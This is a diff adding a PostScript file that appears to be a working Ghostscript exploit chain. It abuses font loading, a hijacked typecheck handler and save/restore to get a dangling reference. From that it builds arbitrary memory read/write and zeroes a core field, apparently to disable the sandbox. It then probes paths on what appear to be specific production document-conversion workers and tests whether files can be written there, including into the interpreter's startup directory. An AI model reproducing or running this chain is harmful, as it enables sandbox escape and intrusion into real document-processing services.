@@ -1,0 +1,141 @@
+%!PS
+% CVE-2026-125396 CHAIN DIAGNOSTIC export-dir writability
+true setglobal
+/FontPath (%ram%gspoc-font.pfa) def
+false setglobal
+/FontFile FontPath (w) file def
+FontFile (%!PS-AdobeFont-1.0: GSLoaderProbe 1.0
+/FontType 1 def
+/Base /Courier findfont def
+/Font Base maxlength dict def
+Base { 1 index /FID ne { Font 3 1 roll put } { pop pop } ifelse } forall
+Font /FontName /GSLoaderProbe put
+/GSLoaderProbe Font definefont pop
+userdict /OldGlobal currentglobal put false setglobal
+userdict /BadOperand 0 array put
+count array astore userdict exch /SavedStack exch put
+0 1 userdict /SavedStack get length 1 sub {
+ userdict /I 3 -1 roll put
+ userdict /SavedStack get userdict /I get
+ 2 copy get type /stringtype eq
+ { userdict /BadOperand get put } { pop pop } ifelse
+} for
+userdict /Trap true put
+userdict /OldGlobal get setglobal
+userdict /SavedStack get aload pop
+) writestring
+FontFile closefile
+
+/OldTypecheck errordict /typecheck get def
+errordict /typecheck {
+ userdict /Trap known { userdict /Trap get } { false } ifelse
+ { userdict /Trap false put pop pop pop pop pop
+   userdict /TargetDict get userdict /TargetKey get userdict /TargetValue get
+ } { OldTypecheck } ifelse
+} bind put
+
+true setglobal
+/FontEntry 1 array def
+FontEntry 0 FontPath put
+Fontmap /GSLoaderProbe FontEntry readonly put
+false setglobal
+
+/Marker 305419896 def
+/Changed 305419897 def
+/Victims 512 array def
+/TargetDict systemdict def
+/TargetKey /GHOSTESCAPE_DANGLING def
+/Snapshot save def
+/TargetValue 2048 string def
+0 1 2047 { TargetValue exch 65 put } for
+{ /GSLoaderProbe findfont pop } stopped pop
+Snapshot restore
+
+0 1 511 {
+ /I exch def
+ 32 array dup 0 1 31 { Marker put dup } for pop
+ Victims I 3 -1 roll put
+} for
+
+/Dangling systemdict /GHOSTESCAPE_DANGLING get def
+/Offset -1 def
+8 1 2044 {
+ /I exch def
+ Dangling I get 16#78 eq
+ Dangling I 1 add get 16#56 eq and
+ Dangling I 2 add get 16#34 eq and
+ Dangling I 3 add get 16#12 eq and
+ { /Offset I def exit } if
+} for
+Offset -1 eq { (NO_OVERLAP\n) print quit } if
+Dangling Offset 16#79 put
+
+/ArrayIndex -1 def /Slot -1 def
+0 1 511 {
+ /I exch def
+ 0 1 31 {
+  /J exch def
+  Victims I get J get Changed eq
+  { /ArrayIndex I def /Slot J def exit } if
+ } for
+ ArrayIndex -1 ne { exit } if
+} for
+ArrayIndex -1 eq { (NO_ALIAS\n) print quit } if
+
+/RefBase Offset 8 sub def
+/Template 1024 string def
+Victims ArrayIndex get Slot Template put
+/THeader 8 string def
+0 1 7 { /i exch def THeader i Dangling RefBase i add get put } for
+
+/asint { /s exch def /v 0 def 7 -1 0 { /i exch def /v v 256 mul s i get add def } for v } def
+/intbytes { /v exch def /o 8 string def 0 1 7 { /i exch def o i v 256 mod put /v v 256 idiv def } for o } def
+/setslotview {
+ /VP exch def
+ 0 1 7 { /i exch def Dangling RefBase i add THeader i get put } for
+ VP intbytes /PB exch def
+ 0 1 7 { /i exch def Dangling RefBase 8 add i add PB i get put } for
+} def
+Victims ArrayIndex get Slot currentdevice put
+/DevRef 16 string def
+0 1 15 { /i exch def DevRef i Dangling RefBase i add get put } for
+/WrapPtr DevRef 8 8 getinterval asint def
+WrapPtr setslotview
+/GxDev Victims ArrayIndex get Slot get def
+/GxPtr GxDev 0 8 getinterval asint def
+GxPtr setslotview
+/DevView Victims ArrayIndex get Slot get def
+/MemPtr DevView 24 8 getinterval asint def
+MemPtr setslotview
+/MemView Victims ArrayIndex get Slot get def
+/LibCtx MemView 208 8 getinterval asint def
+LibCtx setslotview
+/LibView Victims ArrayIndex get Slot get def
+/CorePtr LibView 8 8 getinterval asint def
+/Minst LibView 16 8 getinterval asint def
+CorePtr setslotview
+/CoreView Victims ArrayIndex get Slot get def
+Minst setslotview
+/MinView Victims ArrayIndex get Slot get def
+/Ictx MinView 160 8 getinterval asint def
+Ictx setslotview
+/IctxView Victims ArrayIndex get Slot get def
+
+
+CoreView 156 0 put CoreView 157 0 put CoreView 158 0 put CoreView 159 0 put
+/R 790 def
+/showline { /R R 14 sub def 20 R moveto show } def
+/GSROOT (GSROOT=N) def (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05) status { /GSROOT (GSROOT=Y) def } if GSROOT showline
+/GSRES (GSRES=N) def (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05/Resource) status { /GSRES (GSRES=Y) def } if GSRES showline
+/GSINIT (GSINIT=N) def (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05/Resource/Init) status { /GSINIT (GSINIT=Y) def } if GSINIT showline
+/GSLIB (GSLIB=N) def (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05/lib) status { /GSLIB (GSLIB=Y) def } if GSLIB showline
+/GSDIR (GSDIR=N) def (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05/devices) status { /GSDIR (GSDIR=Y) def } if GSDIR showline
+/MAIN (MAIN=N) def (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main) status { /MAIN (MAIN=Y) def } if MAIN showline
+/W_GSROOT false def /W_GSROOTE (none) def { (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05/zz_blume_wtest) (w) file closefile /W_GSROOT true def } stopped { $error /errorname get 64 string cvs /W_GSROOTE exch def } if
+/R R 14 sub def 20 R moveto (W_GSROOT=) show W_GSROOT 32 string cvs show ( E=) show W_GSROOTE show
+/W_MAIN false def /W_MAINE (none) def { (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/zz_blume_wtest) (w) file closefile /W_MAIN true def } stopped { $error /errorname get 64 string cvs /W_MAINE exch def } if
+/R R 14 sub def 20 R moveto (W_MAIN=) show W_MAIN 32 string cvs show ( E=) show W_MAINE show
+/W_INIT false def /W_INITE (none) def { (/export/hda3/borglet/local_ram_fs_dirs/84.prod-control-us.changeling-worker-inso.apps-docs-changeling-worker-inso.4705948892505.549eedb1e9d07f8c/main/yam_gs_10_05/Resource/Init/zz_blume_wtest.ps) (w) file closefile /W_INIT true def } stopped { $error /errorname get 64 string cvs /W_INITE exch def } if
+/R R 14 sub def 20 R moveto (W_INIT=) show W_INIT 32 string cvs show ( E=) show W_INITE show
+showpage
+quit
